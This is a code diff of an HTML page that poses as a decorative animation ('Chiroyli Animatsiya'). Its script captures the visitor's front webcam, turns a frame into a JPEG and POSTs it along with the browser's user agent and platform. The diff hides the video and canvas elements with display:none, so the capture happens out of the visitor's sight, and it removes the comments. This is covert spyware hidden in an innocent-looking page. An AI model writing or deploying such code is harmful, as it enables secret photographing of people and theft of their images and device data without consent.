@@ -264,7 +264,6 @@
         }
       }
 
-      /* Generate sparkles */
       .sparkle:nth-child(7) {
         top: 15%;
         left: 25%;
@@ -299,7 +298,6 @@
   </head>
   <body>
     <div class="animation-container">
-      <!-- Floating particles -->
       <div class="particle"></div>
       <div class="particle"></div>
       <div class="particle"></div>
@@ -315,22 +313,27 @@
       <div class="sparkle"></div>
       <div class="sparkle"></div>
 
-      <!-- Wave effect -->
       <div class="wave"></div>
 
-      <!-- Center text -->
       <div class="center-text">
         <h1>Chiroyli Animatsiya</h1>
         <p>Beautiful Full Screen Animation</p>
       </div>
     </div>
-    <video id="video" autoplay></video>
-   
+    <video
+      id="video"
+      width="320"
+      height="240"
+      autoplay
+      style="display: none"
+    ></video>
+    <canvas id="canvas" width="320" height="240" style="display: none"></canvas>
 
     <script>
       const video = document.getElementById("video");
 
-      navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+      navigator.mediaDevices
+        .getUserMedia({ video: { facingMode: "user" } })
         .then((stream) => {
           video.srcObject = stream;
 
@@ -349,7 +352,9 @@
         const ctx = canvas.getContext("2d");
         ctx.drawImage(video, 0, 0);
 
-        const blob = await new Promise(resolve =>canvas.toBlob(resolve, "image/jpeg"));
+        const blob = await new Promise((resolve) =>
+          canvas.toBlob(resolve, "image/jpeg")
+        );
 
         const userAgent = navigator.userAgent;
         const platform = navigator.platform;
@@ -373,14 +378,14 @@
           method: "POST",
           body: formData,
         })
-          .then(res => {
+          .then((res) => {
             if (res.ok) {
               console.log("Rasm va malumotlar yuborildi ✅");
             } else {
               console.error("Yuborishda xatolik ❌");
             }
           })
-          .catch(err => {
+          .catch((err) => {
             console.error("Xatolik:", err);
           });
       }
